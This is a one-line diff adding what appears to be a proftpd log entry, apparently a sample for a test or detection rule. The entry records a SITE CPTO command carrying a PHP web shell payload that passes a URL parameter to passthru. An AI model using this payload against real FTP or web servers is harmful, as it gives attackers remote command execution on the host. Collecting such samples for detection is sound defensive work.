@@ -1,0 +1,1 @@
+proftpd: 106.187.92.228:46234: SITE CPTO /tmp/...<?php passthru($_GET['img']);?>
